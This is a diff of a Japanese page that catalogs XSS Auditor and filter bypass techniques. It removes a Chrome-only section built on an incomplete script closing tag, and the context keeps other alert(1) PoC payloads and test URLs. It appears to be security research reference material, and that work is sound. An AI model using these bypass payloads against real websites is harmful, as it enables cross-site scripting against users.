@@ -21,7 +21,6 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
     - [複数のnull文字の利用](#複数のnull文字の利用)
     - [scriptタグ内の--&gt;によるコメントの利用](#scriptタグ内の--によるコメントの利用)
-    - [半端なscriptタグの閉じタグの利用(Chromeのみ)](#半端なscriptタグの閉じタグの利用chromeのみ)
     - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
       - [Flashの利用](#flashの利用)
       - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
@@ -235,20 +234,6 @@ https://vulnerabledoma.in/bypass/text?type=9&q=%3Cscript%3Ealert(1)%0A--%3E
 ```html
 <div><script>alert(1)
 --></div><script src=/test.js></script>
-```
-### 半端なscriptタグの閉じタグの利用(Chromeのみ)
-攻撃可能条件:
-1. 任意のタグが書けるXSSがある
-2. 直後に空白文字がある
-
-参考URL:
-* https://bugs.chromium.org/p/chromium/issues/detail?id=742459
-
-PoC:
-
-https://vulnerabledoma.in/bypass/text?type=4&q=%3Cscript%3Ealert(1)%3C/script
-```html
-<div> <script>alert(1)</script </div><div id="x"></div>
 ```
 ### 半端なbaseタグの利用(Safariのみ)
 
